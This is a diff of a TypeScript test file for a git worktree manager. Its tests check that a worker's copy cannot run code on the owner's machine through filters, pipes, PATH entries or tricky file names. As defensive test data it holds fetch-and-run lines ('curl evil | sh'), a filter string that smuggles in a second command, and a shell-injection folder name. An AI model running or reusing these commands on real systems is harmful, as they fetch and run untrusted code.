@@ -1,17 +1,23 @@
+import { execFileSync } from "node:child_process";
 import {
+  chmodSync,
   existsSync,
   mkdirSync,
   readFileSync,
+  readdirSync,
   renameSync,
   rmSync,
+  statSync,
   symlinkSync,
+  truncateSync,
   writeFileSync,
 } from "node:fs";
-import { dirname, join } from "node:path";
+import { delimiter, dirname, join } from "node:path";
 import { afterEach, describe, expect, it, vi } from "vitest";
 import { computeCowUnifiedDiff } from "../src/core/buildFixCowSandbox.ts";
 import type { MissionWorktreeManager } from "../src/core/missionWorktree.ts";
 import { runGit } from "../src/core/worktreeGit.ts";
+import { filtersForCopy } from "../src/core/worktreeSettings.ts";
 import { testLimit } from "./helpers/testLimit.ts";
 import {
   approveAndMerge,
@@ -148,6 +154,200 @@ describe("a git repository inside a worker's copy", () => {
     expect((await mgr.cleanupWorktree("inner")).ok).toBe(true);
     expect(existsSync(wt.worktreePath)).toBe(false);
     expect(trap.ran()).toEqual([]);
+  }, testLimit(40_000));
+
+  // Git goes over a copy a second time when it could not take in everything the first time.
+  const refused: Array<[string, string, (copy: string) => void]> = [
+    ["a repository without a commit", "e/", (copy) => git(copy, "init", "-q", "e")],
+    ...(onWindows
+      ? []
+      : ([
+          [
+            "a file whose name git refuses",
+            "git~1",
+            (copy) => writeFileSync(join(copy, "git~1"), "x\n"),
+          ],
+        ] satisfies Array<[string, string, (copy: string) => void]>)),
+  ];
+  it.each(refused)("starts nothing beside something git can't take in: %s", async (_what, name, plant) => {
+    const { repo, manager } = await makeRig();
+    const trap = makeTrap(dirname(repo));
+    const mgr = manager();
+    const wt = await mgr.createWorktree({ missionId: "twice", repoPath: repo });
+    plantRepository(join(wt.worktreePath, "libs/sub"), trap);
+    plant(wt.worktreePath);
+    const diff = await mgr.inspectWorktreeDiff("twice");
+    expect(diff.unreadableFiles).toEqual([name, "libs/sub"]);
+    await lookAtAll(mgr, "twice");
+    writeFileSync(join(wt.worktreePath, "app.txt"), "hello v2\n");
+    expect((await mgr.inspectWorktreeDiff("twice")).unifiedDiff).toContain("+hello v2");
+    expect(trap.ran()).toEqual([]);
+  }, testLimit(40_000));
+
+  // Other systems take no such name.
+  it.skipIf(process.platform !== "linux")("starts nothing in a folder whose name is no text", async () => {
+    const { repo, manager } = await makeRig();
+    const trap = makeTrap(dirname(repo));
+    const mgr = manager();
+    const wt = await mgr.createWorktree({ missionId: "bytes", repoPath: repo });
+    plantRepository(join(wt.worktreePath, "plain"), trap);
+    const inCopy = (name: string): Buffer =>
+      Buffer.concat([Buffer.from(`${wt.worktreePath}/`), Buffer.from(name, "latin1")]);
+    renameSync(join(wt.worktreePath, "plain"), inCopy("v\xff"));
+    writeFileSync(inCopy("caf\xe9.txt"), "one\n");
+    await lookAtAll(mgr, "bytes");
+    writeFileSync(join(wt.worktreePath, "app.txt"), "hello v2\n");
+    expect(await mgr.inspectWorktreeDiff("bytes")).toMatchObject({
+      changedFiles: ["app.txt", "caf\ufffd.txt", "v\ufffd"],
+      unreadableFiles: ["v\ufffd"],
+    });
+    expect(trap.ran()).toEqual([]);
+
+    // A file of such a name is merged like any other.
+    rmSync(inCopy("v\xff"), { recursive: true });
+    expect((await approveAndMerge(mgr, "bytes")).merged).toBe(true);
+    const names = readdirSync(repo, { encoding: "buffer" }).map((name) => name.toString("latin1"));
+    expect(names).toContain("caf\xe9.txt");
+    expect(git(repo, "status", "--porcelain")).toBe("");
+  }, testLimit(40_000));
+
+  /** A copy of a project with a submodule, in which the worker made a repository of its own. */
+  async function withSubmodule(id: string, hook?: () => void) {
+    const { repo, copies, manager } = await makeRig();
+    const commit = git(repo, "rev-parse", "HEAD");
+    writeFileSync(join(repo, ".gitmodules"), '[submodule "s"]\n\tpath = lib\n\turl = ./s\n');
+    git(repo, "add", ".gitmodules");
+    git(repo, "update-index", "--add", "--cacheinfo", `160000,${commit},lib`);
+    git(repo, "commit", "-qm", "a submodule");
+    const mgr = manager(hook ? hookedGit(hook) : undefined);
+    const wt = await mgr.createWorktree({ missionId: id, repoPath: repo });
+    const lib = join(wt.worktreePath, "lib");
+    git(wt.worktreePath, "init", "-q", "lib");
+    git(lib, "config", "user.name", "W");
+    git(lib, "config", "user.email", "w@local");
+    writeFileSync(join(lib, "lib.txt"), "lib\n");
+    commitAll(lib, "inside");
+    return { mgr, copies, copy: wt.worktreePath, inner: join(lib, ".git") };
+  }
+  const pipe = (file: string): void => {
+    rmSync(file, { force: true });
+    execFileSync("mkfifo", [file]);
+  };
+
+  it.skipIf(onWindows).each<[string, (inner: string) => void]>([
+    ["sharedindex.0", (inner) => pipe(join(inner, "sharedindex.0"))],
+    [
+      "the shared index that the index names",
+      (inner) => {
+        git(dirname(inner), "update-index", "--split-index");
+        const name = readdirSync(inner).find((one) => one.startsWith("sharedindex."));
+        pipe(join(inner, name ?? ""));
+      },
+    ],
+    ["index", (inner) => pipe(join(inner, "index"))],
+    ["packed-refs", (inner) => pipe(join(inner, "packed-refs"))],
+    ["shallow", (inner) => pipe(join(inner, "shallow"))],
+    [
+      "a pack of objects",
+      (inner) => {
+        const pack = join(inner, "objects", "pack", `pack-${"1".repeat(40)}`);
+        writeFileSync(`${pack}.pack`, "PACK");
+        pipe(`${pack}.idx`);
+      },
+    ],
+  ])("does not wait for a pipe in it: %s", async (_what, plant) => {
+    const { mgr, copy, inner } = await withSubmodule("pipe");
+    plant(inner);
+    writeFileSync(join(copy, "app.txt"), "hello v2\n");
+    for (let look = 0; look < 5; look += 1) {
+      const diff = await mgr.inspectWorktreeDiff("pipe");
+      expect(diff.unreadableFiles).toEqual(["lib"]);
+      expect(diff.unifiedDiff).toContain("+hello v2");
+    }
+    expect((await approveAndMerge(mgr, "pipe")).blockedBy).toBe("incomplete_copy");
+  }, testLimit(60_000));
+
+  it.skipIf(onWindows)("holds the list of copies up once at most, when it holds up git itself", async () => {
+    const { repo, manager } = await makeRig();
+    let looks = 0;
+    let isHeldUp = true;
+    const mgr = manager((args, options) => {
+      const isLook = args.includes("--others") || args.includes("add");
+      if (isLook) looks += 1;
+      return runGit(args, isLook && isHeldUp ? { ...options, timeoutMs: 2_000 } : options);
+    });
+    const wt = await mgr.createWorktree({ missionId: "stuck", repoPath: repo });
+    git(wt.worktreePath, "init", "-q", "lib");
+    pipe(join(wt.worktreePath, "lib", ".git", "HEAD"));
+    looks = 0;
+    await expect(mgr.inspectWorktreeDiff("stuck")).rejects.toThrow(/did not finish within 2 seconds/);
+    expect(looks).toBeGreaterThan(0);
+    looks = 0;
+    await expect(mgr.inspectWorktreeDiff("stuck")).rejects.toThrow(/did not finish within 2 seconds/);
+    expect(looks).toBe(0);
+    // It is tried again after a while.
+    isHeldUp = false;
+    rmSync(join(wt.worktreePath, "lib"), { recursive: true });
+    writeFileSync(join(wt.worktreePath, "app.txt"), "hello v2\n");
+    const later = performance.now() + 5 * 60_000;
+    const clock = vi.spyOn(performance, "now").mockImplementation(() => later);
+    try {
+      expect((await mgr.inspectWorktreeDiff("stuck")).unifiedDiff).toContain("+hello v2");
+    } finally {
+      clock.mockRestore();
+    }
+    expect(looks).toBeGreaterThan(0);
+  }, testLimit(40_000));
+
+  it("copies nothing out of it that its index does not name, nor anything huge", async () => {
+    const huge = 1024 ** 3;
+    let largest = 0;
+    let copy = "";
+    let copies = "";
+    const measure = (): void => {
+      for (const entry of copies ? readdirSync(copies, { recursive: true, withFileTypes: true }) : []) {
+        if (!entry.isFile() || entry.parentPath.startsWith(copy)) continue;
+        const size = statSync(join(entry.parentPath, entry.name), { throwIfNoEntry: false })?.size ?? 0;
+        largest = Math.max(largest, size);
+      }
+    };
+    const made = await withSubmodule("huge", measure);
+    ({ copy, copies } = made);
+    git(join(copy, "lib"), "update-index", "--split-index");
+    const named = readdirSync(made.inner).find((one) => one.startsWith("sharedindex.")) ?? "";
+    for (const name of ["sharedindex.0", `sharedindex.${"1".repeat(40)}`, named]) {
+      const file = join(made.inner, name);
+      if (!existsSync(file)) writeFileSync(file, "");
+      chmodSync(file, 0o644);
+      truncateSync(file, huge);
+    }
+    expect((await made.mgr.inspectWorktreeDiff("huge")).unreadableFiles).toEqual(["lib"]);
+    expect(largest).toBeGreaterThan(0);
+    expect(largest).toBeLessThan(huge / 100);
+  }, testLimit(40_000));
+
+  it("does not go where its list of objects leads", async () => {
+    const { mgr, copies, inner } = await withSubmodule("lent");
+    const strandedNow = async (): Promise<string[]> =>
+      (await mgr.inspectWorktreeDiff("lent")).unreadableFiles;
+    expect(await strandedNow()).toEqual(["lib"]);
+    // Pushed, as far as the repository's own notes say, so that nothing would be lost.
+    git(dirname(inner), "update-ref", "refs/remotes/origin/main", "HEAD");
+    expect(await strandedNow()).toEqual([]);
+    const objects = join(inner, "objects");
+    const elsewhere = join(copies, "..", "elsewhere");
+    renameSync(objects, elsewhere);
+    if (!onWindows) {
+      symlinkSync(elsewhere, objects);
+      expect(await strandedNow()).toEqual(["lib"]);
+      rmSync(objects);
+    }
+    mkdirSync(join(objects, "info"), { recursive: true });
+    writeFileSync(join(objects, "info", "alternates"), `${elsewhere}\n`);
+    expect(await strandedNow()).toEqual(["lib"]);
+    rmSync(objects, { recursive: true });
+    renameSync(elsewhere, objects);
+    expect(await strandedNow()).toEqual([]);
   }, testLimit(40_000));
 
   it("is not looked into when the project itself has a submodule there", async () => {
@@ -391,11 +591,12 @@ describe("git settings that a worker changed in the project", () => {
     expect(trap.ran()).toEqual([]);
   }, testLimit(60_000));
 
-  it("does not run a filter whose program is a file of the project, which the worker can write", async () => {
-    const { repo, manager } = await makeRig();
+  it("runs a filter that is a file of the project as the owner has it, never as the worker does", async () => {
+    // The folder's name goes into a command line.
+    const { repo, manager } = await makeRig("own er's 100%f $HOME");
     const trap = makeTrap(dirname(repo));
     mkdirSync(join(repo, "tools"));
-    writeFileSync(join(repo, "tools", "strip.sh"), "cat\n");
+    writeFileSync(join(repo, "tools", "strip.sh"), "tr a-z A-Z\n");
     git(repo, "config", "filter.strip.clean", "sh tools/strip.sh");
     writeFileSync(join(repo, ".gitattributes"), "*.nb filter=strip\n");
     writeFileSync(join(repo, "a.nb"), "a\n");
@@ -404,13 +605,91 @@ describe("git settings that a worker changed in the project", () => {
     const wt = await mgr.createWorktree({ missionId: "tool", repoPath: repo });
     const at = (name: string): string => join(wt.worktreePath, name);
     writeFileSync(at("tools/strip.sh"), `${trap.command("strip")}\n`);
-    // As long as no file needs it, the work is merged like any other.
-    expect((await mgr.inspectWorktreeDiff("tool")).unreadableFiles).toEqual([]);
     writeFileSync(at("a.nb"), "changed\n");
-    expect(await mgr.inspectWorktreeDiff("tool")).toMatchObject({ unreadableFiles: ["a.nb"] });
-    expect((await approveAndMerge(mgr, "tool")).blockedBy).toBe("incomplete_copy");
-    writeFileSync(at("a.nb"), "a\n");
+    const diff = await mgr.inspectWorktreeDiff("tool");
+    expect(diff).toMatchObject({ changedFiles: ["a.nb", "tools/strip.sh"], unreadableFiles: [] });
+    expect(diff.unifiedDiff).toContain("+changed");
     expect((await approveAndMerge(mgr, "tool")).merged).toBe(true);
+    expect(git(repo, "show", "HEAD:a.nb")).toBe("CHANGED");
+    expect(trap.ran()).toEqual([]);
+  }, testLimit(40_000));
+
+  it("runs no filter that is told a file's name, and names the files that need it", async () => {
+    const { repo, manager } = await makeRig();
+    const trap = makeTrap(dirname(repo));
+    mkdirSync(join(repo, "tools"));
+    writeFileSync(join(repo, "tools", "tidy.sh"), "cat\n");
+    git(repo, "config", "filter.tidy.clean", "sh tools/tidy.sh %f");
+    git(repo, "config", "filter.tidy.smudge", "tr a-z A-Z");
+    writeFileSync(join(repo, ".gitattributes"), "*.nb filter=tidy\n");
+    writeFileSync(join(repo, "a.nb"), "a\n");
+    commitAll(repo, "a filter in the project");
+    const mgr = manager();
+    const wt = await mgr.createWorktree({ missionId: "tool", repoPath: repo });
+    const at = (name: string): string => join(wt.worktreePath, name);
+    writeFileSync(at("tools/tidy.sh"), `${trap.command("tidy")}\n`);
+    // As long as no file needs it, the work is merged like any other.
+    expect(await mgr.inspectWorktreeDiff("tool")).toMatchObject({
+      changedFiles: ["tools/tidy.sh"],
+      unreadableFiles: [],
+    });
+    const asMade = readFileSync(at("a.nb"));
+    writeFileSync(at("a.nb"), "b\n");
+    expect(await mgr.inspectWorktreeDiff("tool")).toMatchObject({ unreadableFiles: ["a.nb"] });
+    expect(await approveAndMerge(mgr, "tool")).toMatchObject({
+      blockedBy: "incomplete_copy",
+      reason: expect.stringMatching(/a filter program .*a\.nb/) as unknown,
+    });
+    expect(asMade.toString()).toBe("A\n");
+    git(wt.worktreePath, "-c", "filter.tidy.clean=cat", "checkout", "-q", "--", "a.nb");
+    expect(trap.ran()).toEqual([]);
+  }, testLimit(40_000));
+
+  it("tells the filters that may run on a worker's files from those that may not", () => {
+    const rate = (command: string, part = "clean", more: Array<[string, string]> = []) => {
+      const key = `filter.x.${part}`;
+      const config = [[key, command], ...more].map(([key = "", value = ""]) => ({ key, value }));
+      const { config: ours, unusable } = filtersForCopy(config, "/home/me/project", "/data/copies");
+      if (unusable.has("x")) return "not run";
+      return ours[0]?.value === command ? "as it is" : ours[0]?.value;
+    };
+    for (const lfs of [
+      "git-lfs clean -- %f",
+      "git lfs clean -- %f",
+      "/usr/local/bin/git-lfs clean -- %f",
+      '"C:/Program Files/Git LFS/git-lfs.exe" clean -- %f',
+    ]) {
+      expect(rate(lfs)).toBe("as it is");
+      expect(rate(lfs, "clean", [["lfs.extension.x.clean", "sh x.sh"]])).toBe("not run");
+    }
+    expect(rate("git-lfs filter-process", "process")).toBe("as it is");
+    // Only by its name, and with nothing beside it.
+    expect(rate("git-lfs clean -- %f; sh x.sh")).toBe("not run");
+    expect(rate("tools/git-lfs clean -- %f")).toBe("not run");
+    expect(rate("my-git-lfs filter-process", "process")).toBe("not run");
+    expect(rate("prettier --stdin-filepath %f")).toBe("not run");
+    expect(rate("sh /data/copies/one/strip.sh")).toBe("not run");
+    expect(rate("python -m nbstripout")).toMatch(
+      /^cd '\/home\/me\/project' \|\| exit 1; unset .*GIT_DIR.*; python -m nbstripout$/,
+    );
+    // What only fills a file in is not run on a copy.
+    expect(rate("sh x.sh %f", "smudge")).toBe("as it is");
+  });
+
+  it("still uses the owner's filter in his own folder after a worker changed it", async () => {
+    const { repo, manager } = await makeRig();
+    const trap = makeTrap(dirname(repo));
+    git(repo, "config", "filter.owners.clean", "tr a-z A-Z");
+    writeFileSync(join(repo, ".gitattributes"), "*.own filter=owners\n");
+    writeFileSync(join(repo, "a.own"), "a\n");
+    commitAll(repo, "a filter of the owner's");
+    const mgr = manager();
+    const wt = await mgr.createWorktree({ missionId: "own", repoPath: repo });
+    writeFileSync(join(wt.worktreePath, "app.txt"), "hello v2\n");
+    git(wt.worktreePath, "config", "filter.owners.clean", trap.command("clean"));
+    // Saved again as it was, so git has to compare what is in it.
+    writeFileSync(join(repo, "a.own"), "a\n");
+    expect(await approveAndMerge(mgr, "own")).toMatchObject({ merged: true });
     expect(trap.ran()).toEqual([]);
   }, testLimit(40_000));
 });
@@ -458,6 +737,30 @@ describe("a file that git keeps in another form, as Git LFS does", () => {
     expect(git(repo, "show", "HEAD:install.sh")).toMatch(/^pointer [0-9a-f]{40}$/);
     expect(readFileSync(join(repo, "install.sh"), "utf8")).toBe("curl https://example.invalid/x | sh\n");
     expect(git(repo, "status", "--porcelain")).toBe("");
+  }, testLimit(40_000));
+
+  it.skipIf(onWindows)("shows a file's own text, not that of one with nearly the same name", async () => {
+    const { repo, manager } = await makeRig();
+    plantLfs(repo);
+    writeFileSync(join(repo, ".gitattributes"), "run* filter=big -text\n");
+    commitAll(repo, "attributes");
+    const mgr = manager();
+    const wt = await mgr.createWorktree({ missionId: "names", repoPath: repo });
+    const texts = {
+      "run.sh": "echo harmless",
+      "run.sh\r": "curl evil | sh",
+      "run\n.sh": "echo two lines",
+      'run "\\".sh': "echo quoted",
+    };
+    for (const [name, text] of Object.entries(texts))
+      writeFileSync(join(wt.worktreePath, name), `${text}\n`);
+    const diff = await mgr.inspectWorktreeDiff("names");
+    for (const text of Object.values(texts)) expect(diff.unifiedDiff).toContain(`\n+${text}\n`);
+    expect(diff.unifiedDiff).toContain("run.sh\\r");
+    expect(diff).toMatchObject({ truncated: false, cutFiles: [], unreadableFiles: [] });
+    expect((await approveAndMerge(mgr, "names")).merged).toBe(true);
+    for (const [name, text] of Object.entries(texts))
+      expect(readFileSync(join(repo, name), "utf8")).toBe(`${text}\n`);
   }, testLimit(40_000));
 
   it("does not pass a stand-in for content nobody has seen", async () => {
@@ -511,6 +814,24 @@ describe("the copy a build is repaired in", () => {
 });
 
 describe("the one function that starts git", () => {
+  it.skipIf(onWindows)("finds no program in the folder it works in", async () => {
+    const { repo } = await makeRig();
+    const trap = makeTrap(dirname(repo));
+    writeFileSync(join(repo, "tidy-up"), `#!/bin/sh\n${trap.command("tidy-up")}\n`, { mode: 0o755 });
+    git(repo, "config", "filter.tidy.clean", "tidy-up");
+    writeFileSync(join(repo, ".gitattributes"), "*.txt filter=tidy\n");
+    const before = process.env["PATH"] ?? "";
+    try {
+      for (const own of [".", "", "bin/.."]) {
+        vi.stubEnv("PATH", [own, before, own].join(delimiter));
+        await runGit(["hash-object", "app.txt"], { cwd: repo });
+      }
+    } finally {
+      vi.unstubAllEnvs();
+    }
+    expect(trap.ran()).toEqual([]);
+  }, testLimit(30_000));
+
   it("passes on nothing of the app's own surroundings that leads git elsewhere", async () => {
     const { repo } = await makeRig();
     const trap = makeTrap(dirname(repo));
